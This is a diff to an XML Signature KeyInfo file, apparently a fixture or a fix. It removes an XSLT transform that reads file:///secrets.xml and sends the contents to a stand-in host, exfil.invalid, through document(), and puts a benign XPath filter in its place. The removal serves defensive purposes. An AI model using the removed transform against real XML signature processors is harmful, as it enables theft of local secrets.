@@ -1,14 +1,9 @@
 <?xml version="1.0" encoding="UTF-8"?>
 <ds:KeyInfo xmlns:ds="http://www.w3.org/2000/09/xmldsig#">
-  <ds:RetrievalMethod URI="file:///secrets.xml">
+  <ds:RetrievalMethod URI="file:///secrets.xml" Type="http://www.w3.org/2000/09/xmldsig#X509Data">
     <ds:Transforms>
-      <ds:Transform Algorithm="http://www.w3.org/TR/1999/REC-xslt-19991116">
-        <xsl:stylesheet xmlns:xsl="http://www.w3.org/1999/XSL/Transform" version="1.0">
-          <xsl:template match="/">
-            <xsl:variable name="d" select="normalize-space(.)"/>
-            <xsl:copy-of select="document(concat('http://exfil.invalid/', $d))"/>
-          </xsl:template>
-        </xsl:stylesheet>
+      <ds:Transform Algorithm="http://www.w3.org/2002/06/xmldsig-filter2">
+        <XPath xmlns="http://www.w3.org/2002/06/xmldsig-filter2" Filter="intersect">/</XPath>
       </ds:Transform>
     </ds:Transforms>
   </ds:RetrievalMethod>
